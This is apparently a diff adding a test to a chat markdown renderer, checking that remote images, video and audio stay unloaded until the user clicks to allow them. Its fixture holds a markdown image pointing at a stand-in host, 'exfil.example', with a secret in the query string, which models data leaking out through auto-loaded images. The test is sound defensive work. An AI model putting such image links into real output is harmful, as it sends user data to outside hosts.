@@ -263,6 +263,55 @@ it("loads a host image through the page's own route when there is no environment
   );
 });
 
+describe("remote markdown media", () => {
+  const PIXEL =
+    "data:image/png;base64,iVBORw0KGgoAAAANSUhEUgAAAAEAAAABCAQAAAC1HAwCAAAAC0lEQVR42mNkYAAAAAYAAjCB0C8AAAAASUVORK5CYII=";
+  const remoteElements = (container: HTMLElement) =>
+    [...container.querySelectorAll("img, video, audio, source")].filter((element) =>
+      /exfil|media\.example/.test(element.getAttribute("src") ?? ""),
+    );
+
+  it("fetches nothing remote until the user loads that one item", async () => {
+    setup();
+    await using screen = await render(
+      <HostImageUrlContext value={() => PIXEL}>
+        <ChatMarkdown
+          cwd={undefined}
+          text={[
+            "Inline ![tracker](https://exfil.example/p.png?d=secret) here.",
+            "",
+            "![chart](//other-exfil.example/c.png)",
+            "",
+            "![clip](https://media.example/v.mp4)",
+            "",
+            "![song](https://media.example/s.mp3)",
+            "",
+            "![Shot](</work/shot.png>)",
+          ].join("\n")}
+        />
+      </HostImageUrlContext>,
+    );
+
+    await expect.element(screen.getByAltText("Shot")).toHaveAttribute("src", PIXEL);
+    expect(remoteElements(screen.container)).toEqual([]);
+    expect(screen.container.textContent).toContain("Remote image · tracker · exfil.example");
+    expect(screen.container.textContent).toContain("Remote video · clip · media.example");
+    expect(screen.container.textContent).toContain("Remote audio · song · media.example");
+    expect(
+      screen.container
+        .querySelector('[data-markdown-copy^="![tracker]"]')
+        ?.getAttribute("data-markdown-copy"),
+    ).toBe("![tracker](https://exfil.example/p.png?d=secret)");
+
+    await page.getByRole("button", { name: "Load from exfil.example" }).click();
+
+    await expect
+      .poll(() => remoteElements(screen.container).map((element) => element.getAttribute("src")))
+      .toEqual(["https://exfil.example/p.png?d=secret"]);
+    expect(screen.container.textContent).toContain("Remote image · chart · other-exfil.example");
+  });
+});
+
 it("loads the <picture> source for the current theme through the image route", async () => {
   setup();
   const pixel =
